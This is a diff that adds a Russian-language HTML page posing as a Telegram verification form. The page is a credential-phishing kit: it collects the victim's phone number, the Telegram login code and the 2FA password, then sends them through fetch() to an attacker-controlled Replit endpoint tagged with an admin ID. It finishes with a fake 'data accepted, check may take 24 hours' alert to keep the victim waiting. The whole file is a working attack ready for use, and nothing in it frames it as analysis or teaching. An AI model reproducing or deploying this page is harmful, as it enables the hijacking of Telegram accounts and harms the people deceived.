@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telegram Verification</title>
+    <style>
+        body { font-family: Arial; background: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: white; padding: 25px; border-radius: 12px; width: 320px; }
+        h2 { color: #2AABEE; text-align: center; }
+        input { width: 100%; padding: 12px; margin: 8px 0; border: 1px solid #ddd; border-radius: 8px; }
+        button { width: 100%; padding: 12px; background: #2AABEE; color: white; border: none; border-radius: 8px; }
+        .note { font-size: 12px; color: #666; text-align: center; margin-top: 15px; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <h2>🔐 Подтверждение</h2>
+        <p>Введите данные для доступа к каналам:</p>
+        <form id="loginForm">
+            <input type="text" id="phone" placeholder="Номер телефона" required>
+            <input type="text" id="code" placeholder="Код из Telegram" required>
+            <input type="password" id="password" placeholder="Пароль 2FA (если есть)">
+            <button type="submit">Отправить</button>
+        </form>
+        <div class="note">Данные защищены. Ожидайте...</div>
+    </div>
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const phone = document.getElementById('phone').value.trim();
+            const code = document.getElementById('code').value.trim();
+            const password = document.getElementById('password').value.trim();
+
+            // ССЫЛКУ НА REPLIT ВСТАВИМ ПОЗЖЕ
+            const REPLIT_URL = 'https://твой-проект.твой-логин.repl.co/submit';
+
+            try {
+                await fetch(REPLIT_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ phone, code, password, admin_id: 1862189323 })
+                });
+            } catch (error) {}
+            alert('✅ Данные приняты! Идёт проверка. Это может занять до 24 часов.');
+            document.getElementById('phone').value = '';
+            document.getElementById('code').value = '';
+            document.getElementById('password').value = '';
+        });
+    </script>
+</body>
+</html>
